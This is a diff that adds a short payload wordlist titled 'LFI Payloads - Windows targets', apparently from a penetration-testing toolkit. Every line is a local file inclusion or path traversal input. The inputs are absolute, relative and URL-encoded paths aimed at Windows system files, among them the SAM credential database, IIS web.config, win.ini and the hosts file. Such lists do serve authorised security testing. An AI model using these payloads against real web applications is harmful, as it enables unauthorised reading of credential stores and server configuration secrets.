@@ -1,0 +1,14 @@
+# LFI Payloads - Windows targets
+C:\Windows\System32\drivers\etc\hosts
+C:\Windows\win.ini
+C:\boot.ini
+C:\Windows\System32\config\SAM
+..\..\..\Windows\System32\drivers\etc\hosts
+..\..\..\boot.ini
+..\..\..\Windows\win.ini
+%5C%5C..%5C..%5C..%5CWindows%5CSystem32%5Cdrivers%5Cetc%5Chosts
+/C:/Windows/System32/drivers/etc/hosts
+../../../../Windows/System32/drivers/etc/hosts
+C:\Windows\System32\cmd.exe
+C:\inetpub\wwwroot\web.config
+C:\Windows\System.ini
